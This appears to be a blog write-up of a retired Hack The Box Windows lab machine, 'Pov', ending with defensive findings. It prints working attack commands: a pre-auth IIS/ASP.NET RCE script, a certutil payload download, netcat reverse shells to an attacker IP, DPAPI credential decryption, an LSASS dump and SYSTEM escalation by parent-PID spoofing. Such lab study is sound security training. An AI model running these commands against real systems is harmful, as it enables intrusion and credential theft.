@@ -1,0 +1,322 @@
+<!doctype html>
+<html lang="en" class="no-js theme-dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Pov — Anlen Jeban</title>
+<meta name="description" content="Pre-auth IIS/ASP.NET RCE (CVE-2026-142748), DPAPI connection.xml decryption over Chisel WinRM, and SeDebugPrivilege PPID spoofing to SYSTEM.">
+
+<link rel="canonical" href="https://an1en.github.io/writing/hackthebox-pov/">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="Anlen Jeban">
+<meta property="og:title" content="Pov — Anlen Jeban">
+<meta property="og:description" content="Pre-auth IIS/ASP.NET RCE (CVE-2026-142748), DPAPI connection.xml decryption over Chisel WinRM, and SeDebugPrivilege PPID spoofing to SYSTEM.">
+<meta property="og:url" content="https://an1en.github.io/writing/hackthebox-pov/">
+<meta property="og:image" content="https://an1en.github.io/assets/img/og/hackthebox-pov.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Pov — Anlen Jeban">
+<meta name="twitter:description" content="Pre-auth IIS/ASP.NET RCE (CVE-2026-142748), DPAPI connection.xml decryption over Chisel WinRM, and SeDebugPrivilege PPID spoofing to SYSTEM.">
+<meta name="twitter:image" content="https://an1en.github.io/assets/img/og/hackthebox-pov.png">
+<meta name="twitter:site" content="@4n1En">
+<meta name="twitter:creator" content="@4n1En">
+<meta property="article:published_time" content="2026-12-11">
+
+<link rel="icon" href="../../favicon.svg?v=2" type="image/svg+xml">
+<link rel="icon" href="../../assets/img/favicon-32.png?v=2" sizes="32x32" type="image/png">
+<link rel="apple-touch-icon" href="../../assets/img/favicon-192.png?v=2">
+<link rel="preload" href="../../assets/fonts/source-serif-4-var-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/inter-var-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/site.css">
+<script>document.documentElement.className=documentElement.className.replace('no-js','js');setTimeout(function(){document.documentElement.classList.add('is-ready')},1400);</script>
+</head>
+<body class="theme-dark case-page">
+<a class="skip-link" href="#main">Skip to content</a>
+<header class="site-header" data-header>
+  <div class="wrap header-inner">
+    <a class="wordmark" href="../../">ANLEN JEBAN</a>
+    <nav class="nav" aria-label="Primary">
+      <a href="../../writing/" aria-current="page">Writeups</a>
+      <a href="../../projects/">Projects</a>
+      <a href="../../about/">About</a>
+    </nav>
+    <a class="btn header-cta" href="mailto:anlenjeban7@gmail.com">Get in touch</a>
+    <details class="menu">
+      <summary class="menu__summary">Menu</summary>
+      <div class="menu__panel">
+        <nav aria-label="Mobile">
+          <a href="../../writing/">Writeups</a>
+          <a href="../../projects/">Projects</a>
+          <a href="../../about/">About</a>
+          <a href="mailto:anlenjeban7@gmail.com">Get in touch</a>
+        </nav>
+      </div>
+    </details>
+  </div>
+</header>
+<main id="main">
+
+<article class="post">
+  <div class="post-shell wrap">
+    <header class="post-head" data-reveal>
+      <h1 class="post-title">Pov</h1>
+      <p class="post-deck">A retired Hack The Box Medium Windows Server 2019 machine where a single exposed IIS port chains into pre-authentication ASP.NET RCE, DPAPI credential recovery over a Chisel WinRM tunnel, and <code>SeDebugPrivilege</code> parent-PID spoofing to <code>NT AUTHORITY\SYSTEM</code>.</p>
+      <div class="post-dateline">
+        <time datetime="2026-12-11">December 2026</time>
+        <span>Hack The Box</span>
+        <span>2h 45m</span>
+        <span class="post-dateline__result">Rooted · +650 XP</span>
+      </div>
+      <ul class="post-tags" aria-label="Tags"><li>hackthebox</li><li>windows</li><li>iis</li><li>dpapi</li><li>sedebugprivilege</li></ul>
+    </header>
+
+    <aside class="post-rail"><nav class="toc" aria-label="On this page"><h2>Contents</h2><ul><li><a href="#overview">Overview</a></li><li><a href="#1-recon">1. Recon</a></li><li><a href="#2-foothold-nemesiis-rce">2. Foothold — Pre-Auth ASP.NET RCE</a></li><li><a href="#3-lateral-movement-dpapi-chisel">3. Lateral Movement — DPAPI XML &amp; Chisel WinRM</a></li><li><a href="#4-privilege-escalation-sedebugprivilege">4. Privilege Escalation — SeDebugPrivilege &amp; PPID Spoofing</a></li><li><a href="#5-machine-solved">5. Machine Solved</a></li><li><a href="#summary">Summary</a></li></ul></nav></aside>
+    <div class="post-content">
+      <section class="attack post-attack" data-attack aria-labelledby="attack-title">
+        <h2 id="attack-title">Path at a glance</h2>
+        <p class="attack__lead">7 stages, in order. Select one to see what it gave me and the command that produced it.</p>
+        <div class="attack__stages" role="tablist" aria-label="Attack stages">
+          <button class="attack__stage" type="button" role="tab" id="stage-1" aria-controls="panel-1" aria-selected="true" tabindex="0" data-stage>Nmap scan</button><button class="attack__stage" type="button" role="tab" id="stage-2" aria-controls="panel-2" aria-selected="false" tabindex="-1" data-stage>dev.pov.htb</button><button class="attack__stage" type="button" role="tab" id="stage-3" aria-controls="panel-3" aria-selected="false" tabindex="-1" data-stage>NemesIIS RCE</button><button class="attack__stage" type="button" role="tab" id="stage-4" aria-controls="panel-4" aria-selected="false" tabindex="-1" data-stage>DPAPI XML</button><button class="attack__stage" type="button" role="tab" id="stage-5" aria-controls="panel-5" aria-selected="false" tabindex="-1" data-stage>Chisel WinRM</button><button class="attack__stage" type="button" role="tab" id="stage-6" aria-controls="panel-6" aria-selected="false" tabindex="-1" data-stage>SeDebugPrivilege</button><button class="attack__stage" type="button" role="tab" id="stage-7" aria-controls="panel-7" aria-selected="false" tabindex="-1" data-stage>psgetsys PPID</button>
+        </div>
+        <div class="attack__panel" role="tabpanel" id="panel-1" aria-labelledby="stage-1" data-stage-panel><div><h3>Only IIS 10.0 on port 80</h3><p>A full TCP scan against 10.129.230.183 found a single open port: Microsoft IIS 10.0 on 80/tcp serving pov.htb. No SMB, WinRM, or RDP was exposed externally.</p><p class="attack__gain">Gain: attack surface</p></div><pre><code>nmap -sV -Pn -T4 -A -p- -oN enum.txt 10.129.230.183
+# 80/tcp open http Microsoft IIS httpd 10.0
+# _http-title: pov.htb</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-2" aria-labelledby="stage-2" data-stage-panel hidden><div><h3>Virtual host discovery in Contact Us</h3><p>The Contact Us section on pov.htb referenced email sfitz@pov.htb and linked to dev.pov.htb. Adding dev.pov.htb to /etc/hosts exposed an ASP.NET portfolio under /portfolio/.</p><p class="attack__gain">Gain: ASP.NET target at dev.pov.htb/portfolio/</p></div><pre><code>echo "10.129.230.183 pov.htb dev.pov.htb" | sudo tee -a /etc/hosts
+# http://dev.pov.htb/portfolio/</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-3" aria-labelledby="stage-3" data-stage-panel hidden><div><h3>Pre-auth IIS RCE via CVE-2026-142748</h3><p>Because the host ran an unpatched Server 2019 ASP.NET Framework build, NemesIIS (CVE-2026-142748) matched WinSxS build 4.0.15713.0 and executed commands directly as pov\sfitz. Staging nc.exe with certutil returned a reverse shell to Penelope.</p><p class="attack__gain">Gain: pov\sfitz shell</p></div><pre><code>python3 nemesiis_rce.py --host http://dev.pov.htb/portfolio/
+# [*] matched candidate 1/46: x86_netfx4-aspnet_webadmin...4.0.15713.0
+# pov\sfitz</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-4" aria-labelledby="stage-4" data-stage-panel hidden><div><h3>Decrypting connection.xml via DPAPI</h3><p>Recursive listing of C:\Users\sfitz surfaced Documents\connection.xml containing a PSCredential object for user alaading. Importing the CLIXML inside sfitz’s session decrypted the DPAPI secret in plaintext.</p><p class="attack__gain">Gain: alaading / f8gQ8fynP44ek1m3</p></div><pre><code>(Import-Clixml .\connection.xml).GetNetworkCredential().Password
+# f8gQ8fynP44ek1m3</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-5" aria-labelledby="stage-5" data-stage-panel hidden><div><h3>Reverse-tunneling localhost WinRM</h3><p>netstat -ano showed WinRM listening only on 127.0.0.1:5985. Forwarding port 5985 back to Kali with Chisel allowed Evil-WinRM login as alaading and capture of user.txt.</p><p class="attack__gain">Gain: alaading WinRM &amp; user flag</p></div><pre><code>.\chi.exe client 10.10.15.154:9999 R:127.0.0.1:5985:127.0.0.1:5985
+evil-winrm -i 127.0.0.1 -u alaading -p f8gQ8fynP44ek1m3</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-6" aria-labelledby="stage-6" data-stage-panel hidden><div><h3>SeDebugPrivilege enabled — LSASS dead end</h3><p>whoami /priv revealed SeDebugPrivilege enabled on alaading. Dumping lsass.exe with ProcDump succeeded (45 MB), but offline analysis held no usable administrator hash, prompting a pivot to direct process impersonation.</p><p class="attack__gain">Gain: SeDebugPrivilege confirmed</p></div><pre><code>whoami /priv
+# SeDebugPrivilege  Debug programs  Enabled
+.\proc.exe -accepteula -ma lsass.exe C:\users\alaading\documents\lsass.dmp</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-7" aria-labelledby="stage-7" data-stage-panel hidden><div><h3>PPID spoofing winlogon.exe to SYSTEM</h3><p>Using psgetsys.ps1 (ImpersonateFromParentPid), I targeted winlogon.exe (PID 548) to spawn a child nc.exe reverse shell inheriting winlogon’s NT AUTHORITY\SYSTEM token and reading root.txt.</p><p class="attack__gain">Gain: NT AUTHORITY\SYSTEM &amp; root flag</p></div><pre><code>ImpersonateFromParentPid -ppid 548 -command "c:\windows\system32\cmd.exe" `
+  -cmdargs "/c c:\users\alaading\documents\nc.exe 10.10.15.154 9001 -e powershell"</code></pre></div>
+      </section>
+
+      <details class="toc-mobile"><summary>Contents</summary><nav class="toc" aria-label="On this page"><h2>Contents</h2><ul><li><a href="#overview">Overview</a></li><li><a href="#1-recon">1. Recon</a></li><li><a href="#2-foothold-nemesiis-rce">2. Foothold — Pre-Auth ASP.NET RCE</a></li><li><a href="#3-lateral-movement-dpapi-chisel">3. Lateral Movement — DPAPI XML &amp; Chisel WinRM</a></li><li><a href="#4-privilege-escalation-sedebugprivilege">4. Privilege Escalation — SeDebugPrivilege &amp; PPID Spoofing</a></li><li><a href="#5-machine-solved">5. Machine Solved</a></li><li><a href="#summary">Summary</a></li></ul></nav></details>
+
+      <div class="prose prose--intro">
+        <h2 id="overview">Overview</h2>
+<p>Pov is a retired Medium-rated Windows Server 2019 machine on Hack The Box (<code>10.129.230.183</code>). Externally, only IIS on port <code>80</code> is reachable, yet virtual-host discovery reveals an ASP.NET portfolio that chains into full domain-free host compromise: pre-authentication ASP.NET RCE, DPAPI-encrypted PowerShell credentials decrypted in user context, localhost WinRM access tunneled via Chisel, and <code>SeDebugPrivilege</code> parent-PID spoofing to <code>NT AUTHORITY\SYSTEM</code>.</p>
+        <figure class="post-lead" data-reveal><img src="../../assets/img/writeups/pov-1.webp" alt="Full Nmap scan results against Hack The Box Pov showing only port 80 Microsoft IIS 10.0 open." width="1058" height="403" loading="eager" decoding="async"><figcaption>Nmap scan on Pov: only Microsoft IIS 10.0 on port 80 is exposed externally.</figcaption></figure>
+      </div>
+
+      <div class="prose">
+<p>The attack chain follows four stages:</p>
+<ol>
+<li><strong>Vhost Discovery</strong> — Mapping <code>dev.pov.htb</code> from the Contact Us footer on <code>pov.htb</code></li>
+<li><strong>Pre-Auth ASP.NET RCE</strong> — Exploiting <code>CVE-2026-142748</code> (NemesIIS) on <code>/portfolio/</code> for a shell as <code>pov\sfitz</code></li>
+<li><strong>DPAPI + Chisel Pivot</strong> — Decrypting <code>C:\Users\sfitz\Documents\connection.xml</code> and tunneling localhost WinRM (<code>5985</code>) to log in as <code>alaading</code></li>
+<li><strong><code>SeDebugPrivilege</code> Escalation</strong> — Spawning a child shell from <code>winlogon.exe</code> (PID <code>548</code>) via <code>psgetsys.ps1</code> to land as <code>NT AUTHORITY\SYSTEM</code></li>
+</ol>
+
+<h2 id="1-recon">1. Recon</h2>
+<p>A full TCP scan with default scripts and version detection showed a minimal external footprint — only port <code>80</code> responded:</p>
+<pre><code class="language-bash">nmap -sV -Pn -T4 -A -p- -oN enum.txt 10.129.230.183
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Port</th>
+<th>Service</th>
+<th>Version / Notes</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>80/tcp</td>
+<td>HTTP</td>
+<td><code>Microsoft IIS httpd 10.0</code> — title <code>pov.htb</code>, <code>TRACE</code> enabled</td>
+</tr>
+</tbody>
+</table>
+<p>Browsing <code>http://pov.htb/</code> presents a corporate landing page. In the <strong>Contact Us</strong> footer, the copy points directly to a developer subdomain and a username:</p>
+<blockquote><p>“If you want to know more about who is behind this project you can check my profile at <code>dev.pov.htb</code>.” — <code>Email : sfitz@pov.htb</code></p></blockquote>
+<figure><img src="../../assets/img/writeups/pov-2.webp" alt="pov.htb Contact Us section referencing dev.pov.htb and email sfitz@pov.htb." width="1511" height="617" loading="lazy" decoding="async"><figcaption>The Contact Us section on pov.htb leaks both dev.pov.htb and the sfitz username.</figcaption></figure>
+<p>Adding both hostnames to <code>/etc/hosts</code> and browsing <code>http://dev.pov.htb/</code> loads Stephen Fitz’s personal portfolio, which hosts an ASP.NET application under <code>/portfolio/</code>:</p>
+<figure><img src="../../assets/img/writeups/pov-3.webp" alt="Stephen Fitz developer portfolio hosted on dev.pov.htb mentioning ASP.NET." width="1572" height="808" loading="lazy" decoding="async"><figcaption>Stephen Fitz’s portfolio on dev.pov.htb running ASP.NET.</figcaption></figure>
+
+<h2 id="2-foothold-nemesiis-rce">2. Foothold — Pre-Auth ASP.NET RCE</h2>
+<p>Although Pov originally released with a ViewState deserialization path on <code>/portfolio/</code>, the Windows Server 2019 target runs an unpatched .NET Framework 4.x build vulnerable to <strong>NemesIIS (CVE-2026-142748)</strong> — a pre-authentication RCE chain combining legacy path normalization (<code>...</code>), cookieless filter query confusion (<code>/(X(A))/</code>), and unescaped VB.NET <code>#ExternalSource</code> compilation.</p>
+<p>Running the probe against <code>http://dev.pov.htb/portfolio/</code> matched the first WinSxS candidate (<code>x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8</code>) and executed <code>whoami</code> directly as <code>pov\sfitz</code>:</p>
+<pre><code class="language-bash">python3 nemesiis_rce.py --host http://dev.pov.htb/portfolio/
+</code></pre>
+<figure><img src="../../assets/img/writeups/pov-4.webp" alt="nemesiis_rce.py matching WinSxS candidate 1/46 and returning command output pov\sfitz." width="964" height="162" loading="lazy" decoding="async"><figcaption>CVE-2026-142748 confirms unauthenticated code execution as pov\sfitz.</figcaption></figure>
+<p>Passing subsequent commands through the <code>X-Cmd</code> header (<code>--header-cmd</code>) avoids URL segment length limits. I staged <code>nc.exe</code> into <code>C:\Windows\Temp\nc.exe</code> using <code>certutil</code>, verified the <code>38,616</code>-byte binary landed, and fired a reverse shell back to Penelope:</p>
+<pre><code class="language-bash">python3 nemesiis_rce.py --host http://dev.pov.htb/portfolio/ \
+  --winsxs x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8 \
+  --header-cmd \
+  --cmd 'cmd /c certutil -urlcache -split -f http://10.10.15.154:1111/nc.exe C:\Windows\Temp\nc.exe 2&gt;&amp;1 &amp;&amp; echo DOWNLOAD_OK'
+
+python3 nemesiis_rce.py --host http://dev.pov.htb/portfolio/ \
+  --winsxs x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8 \
+  --header-cmd \
+  --cmd 'C:\Windows\Temp\nc.exe -e cmd.exe 10.10.15.154 4444'
+</code></pre>
+<figure><img src="../../assets/img/writeups/pov-5.webp" alt="Staging nc.exe via certutil and launching a reverse shell through the X-Cmd header." width="1213" height="736" loading="lazy" decoding="async"><figcaption>Staging nc.exe with certutil and triggering a reverse shell via X-Cmd.</figcaption></figure>
+<figure><img src="../../assets/img/writeups/pov-6.webp" alt="Penelope listener catching the incoming pov\sfitz shell inside c:\windows\system32\inetsrv." width="1386" height="133" loading="lazy" decoding="async"><figcaption>Penelope catches the initial shell as pov\sfitz.</figcaption></figure>
+
+<h2 id="3-lateral-movement-dpapi-chisel">3. Lateral Movement — DPAPI XML &amp; Chisel WinRM</h2>
+<p>Enumerating <code>C:\Users\sfitz</code> recursively with <code>Get-ChildItem -r</code> uncovered <code>C:\Users\sfitz\Documents\connection.xml</code>, a serialized PowerShell <code>PSCredential</code> (CLIXML) file containing username <code>alaading</code> and a DPAPI-encrypted password blob:</p>
+<figure><img src="../../assets/img/writeups/pov-7.webp" alt="Get-ChildItem listing C:\Users\sfitz\Documents\connection.xml and displaying the PSCredential XML for alaading." width="1696" height="1039" loading="lazy" decoding="async"><figcaption>connection.xml stores a DPAPI-protected PSCredential for user alaading.</figcaption></figure>
+<p>Because PowerShell’s <code>Export-Clixml</code> protects credentials with Windows <strong>DPAPI</strong> scoped to the exporting user and machine, the same account (<code>pov\sfitz</code>) can decrypt it locally in one line:</p>
+<pre><code class="language-powershell">(Import-Clixml .\connection.xml).GetNetworkCredential().Password
+# f8gQ8fynP44ek1m3
+</code></pre>
+<figure><img src="../../assets/img/writeups/pov-8.webp" alt="Decrypting connection.xml with Import-Clixml to recover alaading plaintext password f8gQ8fynP44ek1m3." width="841" height="43" loading="lazy" decoding="async"><figcaption>Import-Clixml decrypts alaading’s password directly inside sfitz’s session.</figcaption></figure>
+<p>Checking listening sockets with <code>netstat -ano</code> showed WinRM (<code>5985</code>) bound only to <code>127.0.0.1</code>. To reach it from Kali, I started a reverse Chisel server on port <code>9999</code>, uploaded <code>chisel.exe</code> to <code>C:\users\Public\chi.exe</code>, and forwarded remote loopback <code>5985</code> back to Kali:</p>
+<pre><code class="language-bash"># On Kali
+chisel server --reverse --port 9999
+</code></pre>
+<figure><img src="../../assets/img/writeups/pov-9.webp" alt="Chisel server running on Kali port 9999 and opening reverse proxy for 127.0.0.1:5985." width="833" height="114" loading="lazy" decoding="async"><figcaption>Chisel server receiving the reverse tunnel for WinRM port 5985.</figcaption></figure>
+<pre><code class="language-powershell"># On Pov (C:\users\Public)
+.\chi.exe client 10.10.15.154:9999 R:127.0.0.1:5985:127.0.0.1:5985
+</code></pre>
+<figure><img src="../../assets/img/writeups/pov-10.webp" alt="Chisel client on Pov connecting back to 10.10.15.154:9999." width="796" height="82" loading="lazy" decoding="async"><figcaption>Chisel client forwarding localhost WinRM to Kali.</figcaption></figure>
+<p>With the tunnel open, <code>evil-winrm</code> authenticated cleanly to <code>127.0.0.1</code> as <code>alaading</code>, exposing <code>C:\Users\alaading\desktop\user.txt</code>:</p>
+<pre><code class="language-bash">evil-winrm -i 127.0.0.1 -u alaading -p f8gQ8fynP44ek1m3
+</code></pre>
+<pre><code class="language-powershell">*Evil-WinRM* PS C:\Users\alaading\desktop&gt; cat user.txt
+[redacted]
+</code></pre>
+<figure><img src="../../assets/img/writeups/pov-11.webp" alt="Evil-WinRM session as alaading reading user.txt with the flag redacted." width="1150" height="500" loading="lazy" decoding="async"><figcaption>User flag captured via Evil-WinRM over the Chisel tunnel (redacted).</figcaption></figure>
+
+<h2 id="4-privilege-escalation-sedebugprivilege">4. Privilege Escalation — SeDebugPrivilege &amp; PPID Spoofing</h2>
+<p>Checking token privileges with <code>whoami /priv</code> showed <code>SeDebugPrivilege</code> enabled on <code>alaading</code>:</p>
+<figure><img src="../../assets/img/writeups/pov-12.webp" alt="whoami /priv output showing SeDebugPrivilege enabled for user alaading." width="661" height="229" loading="lazy" decoding="async"><figcaption>SeDebugPrivilege is enabled on the alaading account.</figcaption></figure>
+<p>The usual first instinct with <code>SeDebugPrivilege</code> is dumping <code>lsass.exe</code>. I uploaded Sysinternals ProcDump and captured a <code>45 MB</code> memory dump (<code>lsass.dmp</code>), but offline inspection in Mimikatz revealed no usable administrator NTLM hash or credential material:</p>
+<pre><code class="language-powershell">.\proc.exe -accepteula -ma lsass.exe C:\users\alaading\documents\lsass.dmp
+</code></pre>
+<figure><img src="../../assets/img/writeups/pov-13.webp" alt="Sysinternals ProcDump writing a 45 MB lsass.dmp file in C:\users\alaading\documents." width="1127" height="546" loading="lazy" decoding="async"><figcaption>ProcDump captures lsass.dmp, though it contained no usable admin hash.</figcaption></figure>
+<p>Instead of chasing credentials, <code>SeDebugPrivilege</code> grants <code>PROCESS_ALL_ACCESS</code> to any process on the host — allowing direct <strong>parent-PID spoofing</strong> against a <code>SYSTEM</code> process. I pulled <code>psgetsys.ps1</code> and <code>nc.exe</code> into <code>C:\Users\alaading\Documents</code>:</p>
+<pre><code class="language-powershell">curl -o psgetsys.ps1 10.10.15.154/psgetsys.ps1
+curl -o nc.exe 10.10.15.154/nc.exe
+</code></pre>
+<figure><img src="../../assets/img/writeups/pov-14.webp" alt="Downloading psgetsys.ps1 and nc.exe into C:\Users\alaading\Documents." width="891" height="49" loading="lazy" decoding="async"><figcaption>Staging psgetsys.ps1 and nc.exe for parent-PID impersonation.</figcaption></figure>
+<p>Listing processes identified <code>winlogon.exe</code> running under PID <code>548</code> as <code>NT AUTHORITY\SYSTEM</code>. Calling <code>ImpersonateFromParentPid</code> from <code>psgetsys.ps1</code> with <code>-ppid 548</code> spawned <code>cmd.exe</code> / <code>nc.exe</code> inheriting <code>winlogon.exe</code>’s <code>SYSTEM</code> access token:</p>
+<pre><code class="language-powershell">Import-Module .\psgetsys.ps1
+ImpersonateFromParentPid -ppid 548 -command "c:\windows\system32\cmd.exe" `
+  -cmdargs "/c c:\users\alaading\documents\nc.exe 10.10.15.154 9001 -e powershell"
+</code></pre>
+<figure><img src="../../assets/img/writeups/pov-15.webp" alt="Process table showing winlogon PID 548 and ImpersonateFromParentPid launching nc.exe." width="1709" height="201" loading="lazy" decoding="async"><figcaption>Targeting winlogon.exe (PID 548) with ImpersonateFromParentPid.</figcaption></figure>
+<p>Penelope caught the reverse shell on port <code>9001</code> as <code>nt authority\system</code>, giving direct read access to <code>C:/users/administrator/desktop/root.txt</code>:</p>
+<pre><code class="language-powershell">whoami
+# nt authority\system
+type c:/users/administrator/desktop/root.txt
+[redacted]
+</code></pre>
+<figure><img src="../../assets/img/writeups/pov-16.webp" alt="Penelope listener catching nt authority\system shell and reading root.txt with the flag redacted." width="1435" height="207" loading="lazy" decoding="async"><figcaption>SYSTEM shell caught in Penelope; root flag redacted.</figcaption></figure>
+
+<h2 id="5-machine-solved">5. Machine Solved</h2>
+<figure><img src="../../assets/img/writeups/pov-17.webp" alt="Hack The Box Pov solved screen showing rank #3767, pwn date 11 Dec 2026, and +650 XP." width="758" height="536" loading="lazy" decoding="async"><figcaption>Machine solved: 11 December 2026.</figcaption></figure>
+<table>
+<thead>
+<tr>
+<th>Detail</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Machine Rank</td>
+<td>#3767</td>
+</tr>
+<tr>
+<td>Pwn Date</td>
+<td>11 Dec 2026</td>
+</tr>
+<tr>
+<td>Machine State</td>
+<td>Retired</td>
+</tr>
+<tr>
+<td>XP Earned</td>
+<td>+650</td>
+</tr>
+</tbody>
+</table>
+
+<h2 id="summary">Summary</h2>
+<table>
+<thead>
+<tr>
+<th>Stage</th>
+<th>Technique</th>
+<th>Outcome</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Discovery</td>
+<td>Full TCP <code>nmap</code> + footer vhost leak</td>
+<td>Found IIS on <code>80</code> &amp; ASP.NET app at <code>dev.pov.htb/portfolio/</code></td>
+</tr>
+<tr>
+<td>Initial Access</td>
+<td>NemesIIS (<code>CVE-2026-142748</code>) + <code>nc.exe</code></td>
+<td>Reverse shell as <code>pov\sfitz</code></td>
+</tr>
+<tr>
+<td>Credential Access</td>
+<td><code>Import-Clixml</code> DPAPI decryption of <code>connection.xml</code></td>
+<td>Recovered <code>alaading:f8gQ8fynP44ek1m3</code></td>
+</tr>
+<tr>
+<td>Lateral Movement</td>
+<td>Chisel reverse tunnel to <code>127.0.0.1:5985</code> + <code>evil-winrm</code></td>
+<td><code>alaading</code> WinRM shell &amp; <code>user.txt</code></td>
+</tr>
+<tr>
+<td>Privilege Escalation</td>
+<td><code>SeDebugPrivilege</code> + <code>psgetsys.ps1</code> PPID <code>548</code> (<code>winlogon.exe</code>)</td>
+<td><code>NT AUTHORITY\SYSTEM</code> shell &amp; <code>root.txt</code></td>
+</tr>
+</tbody>
+</table>
+      </div>
+
+      <section class="findings" aria-labelledby="findings-title">
+        <h2 id="findings-title">Findings and fixes.</h2>
+        <p class="findings__lead">What I would put in the client report: what broke, and what closes it.</p>
+        <div class="findings__grid">
+          <div><h3>What broke</h3><ul><li>The public website leaked internal developer virtual-host and username metadata (<code>dev.pov.htb</code>, <code>sfitz@pov.htb</code>) in its footer.</li><li>The IIS / .NET Framework host lacked the security update patching <code>CVE-2026-142748</code> and ran with legacy path handling enabled, permitting unauthenticated RCE.</li><li>A PowerShell <code>connection.xml</code> credential file for <code>alaading</code> was stored inside the web service account’s user profile, allowing <code>sfitz</code> to decrypt it via DPAPI.</li><li>The local user <code>alaading</code> was granted <code>SeDebugPrivilege</code>, allowing arbitrary process handle access and parent-PID token inheritance from <code>winlogon.exe</code>.</li></ul></div>
+          <div><h3>What closes it</h3><ul><li>Remove internal staging/developer hostnames and employee usernames from public-facing web footers, and keep dev vhosts isolated behind VPN/IP allowlists.</li><li>Apply the Microsoft security patch for <code>CVE-2026-142748</code>, target .NET Framework <code>4.6.2+</code> with legacy path handling disabled, and isolate IIS AppPools under least-privilege virtual accounts.</li><li>Eliminate static <code>Export-Clixml</code> credential files from service profiles; use gMSA or dedicated secrets management instead.</li><li>Audit and strip <code>SeDebugPrivilege</code> from non-administrative accounts and monitor for suspicious parent-PID spoofing against protected system processes (<code>winlogon.exe</code>, <code>lsass.exe</code>).</li></ul></div>
+        </div>
+        <div class="lesson">
+          <h3>What I’d do differently</h3>
+          <p>When <code>whoami /priv</code> showed <code>SeDebugPrivilege</code>, I spent extra time dumping <code>lsass.exe</code> with ProcDump and transferring a <code>45 MB</code> dump offline only to find no usable admin hash. With <code>SeDebugPrivilege</code> on a standalone host, spawning a child process from a <code>SYSTEM</code> parent like <code>winlogon.exe</code> via <code>ImpersonateFromParentPid</code> is both faster and avoids touching LSASS memory altogether.</p>
+        </div>
+        <p class="table-note">Flags are redacted. The full lab report is available on request.</p>
+      </section>
+
+      <a class="next-case" href="../hackthebox-postman/">
+        <div>
+          <p class="next-case__title">Postman</p>
+        </div>
+        <span class="next-case__arrow" aria-hidden="true">→</span>
+      </a>
+    </div>
+  </div>
+</article>
+
+</main>
+<footer class="site-footer">
+  <div class="wrap footer-grid">
+    <div>
+      <a class="footer-name" href="../../">Anlen Jeban</a>
+      <p>Red team and offensive security researcher. Chennai, India.</p>
+    </div>
+    <nav class="footer-nav" aria-label="Footer">
+      <a href="../../writing/">Writeups</a>
+      <a href="../../projects/">Projects</a>
+      <a href="../../about/">About</a>
+      <a href="../../feed.xml">RSS</a>
+      <a href="https://www.linkedin.com/in/an1en/">LinkedIn</a>
+      <a href="https://github.com/An1En">GitHub</a>
+      <a href="mailto:anlenjeban7@gmail.com">Email</a>
+    </nav>
+    <p class="footer-note">© 2026 Anlen Jeban. Built by hand. No trackers.</p>
+  </div>
+</footer>
+<script src="../../assets/js/site.js" defer></script>
+</body>
+</html>
